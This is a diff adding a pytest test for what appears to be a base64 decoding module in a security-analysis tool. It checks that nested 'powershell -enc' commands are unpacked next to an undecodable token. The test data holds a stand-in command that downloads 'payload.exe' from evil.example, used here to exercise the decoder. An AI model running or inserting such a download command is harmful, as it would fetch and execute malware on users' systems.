@@ -253,3 +253,27 @@ def test_unpack_df_accepts_any_column_name(column):
     result_df = b64.unpack_df(data=input_df, column=column)
     assert result_df["decoded_string"].tolist() == [_TWO_PAD_COMMAND]
     assert result_df[column].tolist() == [encoded]
+
+
+_NESTED_COMMAND = "Invoke-WebRequest http://evil.example/payload.exe"
+_UNDECODABLE_TOKEN = "NotBase64ButLongEnoughToMatchTheSearchPattern"
+
+
+@pytest.mark.parametrize("position", ["before", "after"])
+def test_unpack_decodes_nested_string_next_to_undecodable_one(position, monkeypatch):
+    # the decoder remembers strings that it could not decode: start with none
+    monkeypatch.setattr(b64, "_UNDECODABLE_STRINGS", set())
+    inner = base64.b64encode(_NESTED_COMMAND.encode()).decode()
+    outer = base64.b64encode(f"powershell -enc {inner}".encode()).decode()
+    tokens = [outer, _UNDECODABLE_TOKEN]
+    if position == "before":
+        tokens.reverse()
+
+    first_str, first_df = b64.unpack(input_string=f"cmd {' '.join(tokens)}")
+    second_str, second_df = b64.unpack(input_string=f"cmd {' '.join(tokens)}")
+
+    assert _NESTED_COMMAND in first_str
+    assert _UNDECODABLE_TOKEN in first_str
+    assert _NESTED_COMMAND in first_df["decoded_string"].tolist()
+    assert second_str == first_str
+    assert second_df["decoded_string"].tolist() == first_df["decoded_string"].tolist()
